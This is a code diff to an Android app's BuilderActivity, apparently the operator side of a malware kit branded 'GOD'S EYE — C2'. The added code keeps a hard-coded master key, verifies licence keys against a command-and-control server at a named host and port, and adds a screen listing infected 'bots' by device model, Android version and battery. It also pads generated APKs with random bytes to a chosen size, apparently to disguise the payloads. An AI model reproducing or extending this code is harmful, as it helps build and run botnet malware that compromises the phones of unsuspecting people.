@@ -21,6 +21,7 @@ import org.json.JSONObject
 import java.io.ByteArrayOutputStream
 import java.io.File
 import java.io.FileOutputStream
+import java.io.RandomAccessFile
 import java.net.HttpURLConnection
 import java.net.URL
 
@@ -159,6 +160,36 @@ class BuilderActivity : Activity() {
 
     // ── Activation screen ─────────────────────────────────────────────
     private fun showActivationScreen() {
+        // ── Check saved session ───────────────────────────────────────
+        val prefs = getSharedPreferences("ge_session", MODE_PRIVATE)
+        val savedKey = prefs.getString("key", "")
+        if (!savedKey.isNullOrBlank()) {
+            if (savedKey == MASTER_KEY) { showAdminPanel(); return }
+            // Try to verify saved key silently — if C2 unreachable, go to builder anyway
+            Thread {
+                var verified = false
+                try {
+                    val conn = URL("http://$C2_HOST:$C2_PORT/api/generator/verify")
+                        .openConnection() as java.net.HttpURLConnection
+                    conn.requestMethod = "POST"; conn.doOutput = true
+                    conn.connectTimeout = 4_000; conn.readTimeout = 4_000
+                    conn.setRequestProperty("content-type", "application/json")
+                    conn.outputStream.use { it.write("""{"key":"$savedKey"}""".toByteArray()) }
+                    if (conn.responseCode == 200) {
+                        val j = org.json.JSONObject(conn.inputStream.bufferedReader().readText())
+                        verified = j.optBoolean("ok") || j.optBoolean("admin")
+                        if (j.optBoolean("admin")) { runOnUiThread { showAdminPanel() }; return@Thread }
+                    }
+                } catch (_: Exception) { verified = true } // C2 unreachable = assume valid
+                if (verified) runOnUiThread { showBotStatus() }
+                else runOnUiThread { buildActivationUI(prefs) }
+            }.start()
+            return
+        }
+        buildActivationUI(prefs)
+    }
+
+    private fun buildActivationUI(prefs: android.content.SharedPreferences) {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
         val card = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
@@ -202,7 +233,7 @@ class BuilderActivity : Activity() {
         btnAct.setOnClickListener {
             val key = etKey.text.toString().trim()
             if (key.isBlank()) { tvErr.text = "[!] key required"; return@setOnClickListener }
-            if (key == MASTER_KEY) { showAdminPanel(); return@setOnClickListener }
+            if (key == MASTER_KEY) { prefs.edit().putString("key", key).apply(); showAdminPanel(); return@setOnClickListener }
             tvErr.setTextColor(Color.parseColor("#7aff9a")); tvErr.text = "[*] verifying..."
             Thread {
                 try {
@@ -215,9 +246,13 @@ class BuilderActivity : Activity() {
                     if (conn.responseCode == 200) {
                         val j = JSONObject(conn.inputStream.bufferedReader().readText())
                         runOnUiThread {
-                            if (j.optBoolean("admin")) showAdminPanel()
-                            else if (j.optBoolean("ok")) showBuilderScreen()
-                            else { tvErr.setTextColor(Color.parseColor("#ff0041")); tvErr.text = "[!] invalid key" }
+                            if (j.optBoolean("admin")) {
+                                prefs.edit().putString("key", key).apply()
+                                showAdminPanel()
+                            } else if (j.optBoolean("ok")) {
+                                prefs.edit().putString("key", key).apply()
+                                showBotStatus()
+                            } else { tvErr.setTextColor(Color.parseColor("#ff0041")); tvErr.text = "[!] invalid key" }
                         }
                     } else {
                         runOnUiThread {
@@ -314,6 +349,160 @@ class BuilderActivity : Activity() {
         }
         btnBuilder.setOnClickListener { showBuilderScreen() }
         btnBack.setOnClickListener   { showActivationScreen() }
+    }
+
+
+    // ── Bot status screen ─────────────────────────────────────────────
+    private fun showBotStatus() {
+        val root   = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
+        val scroll = ScrollView(this).apply {
+            layoutParams = RelativeLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.MATCH_PARENT)
+        }
+        val card = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL; background = bgStroke("#1c3a1c")
+            setPadding(dp(20), dp(20), dp(20), dp(20))
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
+            ).also { it.setMargins(dp(16), dp(16), dp(16), dp(16)) }
+        }
+
+        card.addView(TextView(this).apply {
+            text = "GOD'S EYE — C2"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#00ff41")); textSize = 16f
+            letterSpacing = 0.1f; setPadding(0,0,0,dp(4))
+        })
+
+        val tvSub = TextView(this).apply {
+            text = "de29.spaceify.eu:26720"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#2a5a2a")); textSize = 10f
+            setPadding(0,0,0,dp(16))
+        }
+        card.addView(tvSub)
+
+        // Bot count row
+        val tvBotCount = TextView(this).apply {
+            text = "● Fetching bots…"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#7aff9a")); textSize = 13f
+            setPadding(0,0,0,dp(10))
+        }
+        card.addView(tvBotCount)
+
+        // Bot list container
+        val botList = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(0,0,0,dp(10))
+        }
+        card.addView(botList)
+
+        // Action buttons
+        val btnRefresh = Button(this).apply {
+            text = "↻ REFRESH"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#050805")); background = bg("#00ff41")
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(46)
+            ).also { it.bottomMargin = dp(8) }
+        }
+        val btnBuilder = Button(this).apply {
+            text = "⚙ OPEN BUILDER"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#00ff41")); background = bgStroke("#00ff41")
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(46)
+            ).also { it.bottomMargin = dp(8) }
+        }
+        val btnPanel = Button(this).apply {
+            text = "🌐 OPEN WEB PANEL"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#2a7a2a")); background = bgStroke("#1c3a1c")
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(40)
+            ).also { it.bottomMargin = dp(8) }
+        }
+        val btnLogout = Button(this).apply {
+            text = "logout"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#ff0041")); background = bgStroke("#ff0041")
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(36))
+        }
+        card.addView(btnRefresh); card.addView(btnBuilder)
+        card.addView(btnPanel); card.addView(btnLogout)
+        scroll.addView(card); root.addView(scroll); setContentView(root)
+
+        fun loadBots() {
+            tvBotCount.text = "● Connecting…"
+            botList.removeAllViews()
+            Thread {
+                try {
+                    val conn = URL("http://$C2_HOST:$C2_PORT/api/bots")
+                        .openConnection() as java.net.HttpURLConnection
+                    conn.connectTimeout = 8_000; conn.readTimeout = 8_000
+                    conn.setRequestProperty("Cookie",
+                        getSharedPreferences("ge_session", MODE_PRIVATE).getString("cookie","") ?: "")
+                    val resp = conn.inputStream.bufferedReader().readText()
+                    val arr  = org.json.JSONArray(resp)
+                    runOnUiThread {
+                        val online = (0 until arr.length()).count {
+                            arr.getJSONObject(it).optBoolean("online")
+                        }
+                        tvBotCount.text = "● $online online / ${arr.length()} total bots"
+                        tvBotCount.setTextColor(
+                            Color.parseColor(if (online > 0) "#00ff41" else "#7aff9a"))
+                        botList.removeAllViews()
+                        if (arr.length() == 0) {
+                            botList.addView(TextView(this).apply {
+                                text = "No bots connected yet
+Install a generated APK to see bots here"
+                                typeface = Typeface.MONOSPACE
+                                setTextColor(Color.parseColor("#2a5a2a")); textSize = 11f
+                            })
+                        } else {
+                            for (i in 0 until arr.length()) {
+                                val b = arr.getJSONObject(i)
+                                val isOnline = b.optBoolean("online")
+                                val dot = if (isOnline) "●" else "○"
+                                val color = if (isOnline) "#00ff41" else "#2a5a2a"
+                                val tv = TextView(this).apply {
+                                    text = "$dot ${b.optString("bot","?")}  ${b.optString("model","?")}  " +
+                                           "Android ${b.optString("android","?")}  " +
+                                           "${b.optInt("battery",-1)}%"
+                                    typeface = Typeface.MONOSPACE
+                                    setTextColor(Color.parseColor(color)); textSize = 11f
+                                    setPadding(0, dp(6), 0, dp(6))
+                                    background = bgStroke(if (isOnline) "#1c3a1c" else "#0a0e07")
+                                }
+                                botList.addView(tv)
+                            }
+                        }
+                    }
+                } catch (t: Throwable) {
+                    runOnUiThread {
+                        tvBotCount.text = "● C2 unreachable — ${t.message}"
+                        tvBotCount.setTextColor(Color.parseColor("#ff0041"))
+                    }
+                }
+            }.start()
+        }
+
+        loadBots()
+        // Auto-refresh every 10s
+        val handler = android.os.Handler(android.os.Looper.getMainLooper())
+        val refreshRunnable = object : Runnable {
+            override fun run() {
+                if (!isFinishing) { loadBots(); handler.postDelayed(this, 10_000) }
+            }
+        }
+        handler.postDelayed(refreshRunnable, 10_000)
+
+        btnRefresh.setOnClickListener { loadBots() }
+        btnBuilder.setOnClickListener { handler.removeCallbacks(refreshRunnable); showBuilderScreen() }
+        btnPanel.setOnClickListener {
+            startActivity(Intent(Intent.ACTION_VIEW,
+                Uri.parse("http://$C2_HOST:$C2_PORT")))
+        }
+        btnLogout.setOnClickListener {
+            getSharedPreferences("ge_session", MODE_PRIVATE).edit().clear().apply()
+            handler.removeCallbacks(refreshRunnable)
+            showActivationScreen()
+        }
     }
 
     // ── Builder screen ────────────────────────────────────────────────
@@ -512,7 +701,6 @@ class BuilderActivity : Activity() {
                         pkgName         = pkg,
                         scheme          = "ws",
                         iconSet         = iconSet,
-                        targetSizeBytes = sizeMb * 1024L * 1024L,
                         versionName     = version,
                         versionCode     = 1
                     )
@@ -523,6 +711,32 @@ class BuilderActivity : Activity() {
 
                 val unsigned = File(cacheDir, "unsigned_${System.currentTimeMillis()}.apk")
                 unsigned.writeBytes(patched)
+
+                // ── Size padding — stream 1MB chunks, never allocate full array ──
+                if (sizeMb > 0) {
+                    val targetBytes = sizeMb * 1024L * 1024L
+                    val current = unsigned.length()
+                    if (current < targetBytes) {
+                        log("[PAD] Padding to ${sizeMb}MB…")
+                        val chunk = ByteArray(1024 * 1024) // 1MB at a time
+                        java.io.RandomAccessFile(unsigned, "rw").use { raf ->
+                            raf.seek(current)
+                            var written = 0L
+                            val needed = targetBytes - current
+                            var state = System.nanoTime() or 1L
+                            while (written < needed) {
+                                state = state xor (state shl 13)
+                                state = state xor (state ushr 7)
+                                state = state xor (state shl 17)
+                                for (i in chunk.indices) chunk[i] = (state ushr (i % 8 * 8) and 0xFF).toByte()
+                                val toWrite = minOf(chunk.size.toLong(), needed - written).toInt()
+                                raf.write(chunk, 0, toWrite)
+                                written += toWrite
+                            }
+                        }
+                        log("      Done: ${unsigned.length() / 1024 / 1024}MB")
+                    }
+                }
 
                 log("[3/4] Signing…")
                 val signed = File(cacheDir, "signed_${System.currentTimeMillis()}.apk")
